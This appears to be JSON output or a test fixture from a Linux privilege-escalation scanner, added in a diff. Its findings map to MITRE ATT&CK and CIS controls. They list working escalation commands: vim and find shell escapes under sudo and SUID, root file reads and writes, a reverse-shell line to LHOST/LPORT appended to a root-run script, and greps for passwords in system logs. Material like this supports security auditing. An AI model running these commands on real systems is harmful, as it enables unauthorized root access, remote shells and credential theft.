@@ -1,0 +1,149 @@
+{
+  "os": "linux",
+  "total": 5,
+  "findings": [
+    {
+      "type": "sudo",
+      "severity": "CRITICAL",
+      "binary": "vim",
+      "full_path": "/usr/bin/vim",
+      "nopasswd": true,
+      "commands": [
+        "sudo /usr/bin/vim -c ':shell'",
+        "sudo /usr/bin/vim -c ':!/bin/sh' /dev/null",
+        "sudo /usr/bin/vim -c ':set shell=/bin/sh | shell'",
+        "sudo /usr/bin/vim -c ':py import os; os.execl(\"/bin/sh\", \"sh\")'",
+        "sudo /usr/bin/vim -c ':lua os.execute(\"/bin/sh\")'",
+        "sudo /usr/bin/vim -c :terminal /bin/sh",
+        "sudo /usr/bin/vim -c ':redir! >/path/to/output-file | echo \"DATA\" | redir END | q'",
+        "sudo /usr/bin/vim -c ':py print(open(\"/path/to/input-file\").read())'",
+        "sudo /usr/bin/vim -c ':py open(\"/path/to/output-file\",\"w+\").write(\"DATA\")'",
+        "sudo /usr/bin/vim -c ':lua local f=io.open(\"/path/to/input-file\", \"rb\"); io.write(f:read(\"*a\")); io.close(f);'",
+        "sudo /usr/bin/vim -c ':lua local f=io.open(\"/path/to/output-file\", \"wb\"); f:write(\"DATA\"); io.close(f);'",
+        "sudo /usr/bin/vim /path/to/input-file"
+      ],
+      "primary_command": [
+        "sudo /usr/bin/vim -c ':shell'"
+      ],
+      "other_commands": [
+        "sudo /usr/bin/vim -c ':!/bin/sh' /dev/null",
+        "sudo /usr/bin/vim -c ':set shell=/bin/sh | shell'",
+        "sudo /usr/bin/vim -c ':py import os; os.execl(\"/bin/sh\", \"sh\")'",
+        "sudo /usr/bin/vim -c ':lua os.execute(\"/bin/sh\")'",
+        "sudo /usr/bin/vim -c :terminal /bin/sh",
+        "sudo /usr/bin/vim -c ':redir! >/path/to/output-file | echo \"DATA\" | redir END | q'",
+        "sudo /usr/bin/vim -c ':py print(open(\"/path/to/input-file\").read())'",
+        "sudo /usr/bin/vim -c ':py open(\"/path/to/output-file\",\"w+\").write(\"DATA\")'",
+        "sudo /usr/bin/vim -c ':lua local f=io.open(\"/path/to/input-file\", \"rb\"); io.write(f:read(\"*a\")); io.close(f);'",
+        "sudo /usr/bin/vim -c ':lua local f=io.open(\"/path/to/output-file\", \"wb\"); f:write(\"DATA\"); io.close(f);'",
+        "sudo /usr/bin/vim /path/to/input-file"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "CRITICAL",
+      "binary": "find",
+      "full_path": "/usr/bin/find",
+      "matched_as": "find",
+      "commands": [
+        "/usr/bin/find . -exec /bin/sh -p \\; -quit",
+        "/usr/bin/find /path/to/input-file -exec cat {} \\;",
+        "/usr/bin/find / -fprintf /path/to/output-file DATA -quit"
+      ],
+      "primary_command": [
+        "/usr/bin/find . -exec /bin/sh -p \\; -quit"
+      ],
+      "other_commands": [
+        "/usr/bin/find /path/to/input-file -exec cat {} \\;",
+        "/usr/bin/find / -fprintf /path/to/output-file DATA -quit"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "capabilities",
+      "severity": "HIGH",
+      "binary": "systemd-detect-virt",
+      "full_path": "/usr/bin/systemd-detect-virt",
+      "caps": "cap_dac_override,cap_sys_ptrace+ep",
+      "note": "cap_dac_override,cap_sys_ptrace+ep — bypass file read/write/execute permission checks (read /etc/shadow, write /etc/passwd); ptrace any process — inject code into a root process: try reading /etc/shadow (cat /etc/shadow) or overwriting protected files with this binary's file access; no direct shell command exists.",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "conditional",
+      "effect": "bypass file read/write/execute permission checks (read /etc/shadow, write /etc/passwd); ptrace any process — inject code into a root process",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "writable_exec_script",
+      "severity": "HIGH",
+      "description": "Group-writable executable script in system directory — may be called by root",
+      "script_path": "/opt/cube/cube.sh",
+      "commands": [
+        "cat /etc/update-motd.d/* 2>/dev/null | grep -F '/opt/cube/cube.sh'",
+        "grep -r '/opt/cube/cube.sh' /etc/cron* /etc/rc* /etc/init.d/ 2>/dev/null",
+        "# If called by root — append a reverse shell:",
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /opt/cube/cube.sh",
+        "# Then trigger by SSHing in or waiting for cron/service restart"
+      ],
+      "primary_command": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /opt/cube/cube.sh"
+      ],
+      "other_commands": [
+        "cat /etc/update-motd.d/* 2>/dev/null | grep -F '/opt/cube/cube.sh'",
+        "grep -r '/opt/cube/cube.sh' /etc/cron* /etc/rc* /etc/init.d/ 2>/dev/null",
+        "# If called by root — append a reverse shell:",
+        "# Then trigger by SSHing in or waiting for cron/service restart"
+      ],
+      "certainty": "conditional"
+    },
+    {
+      "type": "group",
+      "severity": "HIGH",
+      "group": "adm",
+      "description": "adm group can read system logs - may contain passwords",
+      "commands": [
+        "grep -r 'password\\|passwd\\|secret' /var/log/ 2>/dev/null",
+        "cat /var/log/auth.log | grep -i 'password'"
+      ],
+      "primary_command": [],
+      "other_commands": [
+        "grep -r 'password\\|passwd\\|secret' /var/log/ 2>/dev/null",
+        "cat /var/log/auth.log | grep -i 'password'"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1078 - Valid Accounts",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 8,
+    "modules_total": 30,
+    "modules_matched": 21,
+    "modules_without_section": [
+      "doas",
+      "cron",
+      "shadow_readable",
+      "path_hijack",
+      "nfs",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "service_binary"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
